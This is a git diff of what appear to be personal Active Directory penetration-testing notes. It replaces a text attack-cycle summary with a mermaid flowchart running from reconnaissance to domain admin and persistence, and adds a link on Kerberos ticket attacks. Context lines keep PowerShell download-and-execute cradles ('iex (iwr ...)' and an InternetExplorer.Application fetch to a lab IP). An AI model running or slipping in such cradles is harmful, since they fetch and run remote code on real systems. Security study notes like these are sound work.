@@ -149,8 +149,25 @@ InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://192.168.2.2
 ```sh
 iex (iwr 'http://...')
 ```
-- Attack cycle: recon -> enum -> localprivesc -> admin recon-> lateral mov-> domain admin -> cross domain -> persistance
+```mermaid
+flowchart LR
+    %% Node Styling
+    classDef default fill:#1f2937,stroke:#4b5563,stroke-width:2px,color:#fff;
+    classDef critical fill:#7f1d1d,stroke:#ef4444,stroke-width:2px,color:#fff;
+
+    A[Reconnaissance] --> B[Enumeration]
+    B --> C[Local Privilege Escalation]
+    C --> D[Admin Reconnaissance]
+    D --> E[Lateral Movement]
+    E --> F[Domain Admin]
+    F --> G[Cross-Domain]
+    G --> H[Persistence]
+
+    %% Apply highlight to critical milestone
+    %%class F critical;
+```
 - powershell and wmi
+- https://www.sans.org/blog/kerberos-in-the-crosshairs-golden-tickets-silver-tickets-mitm-and-more
 
 
 
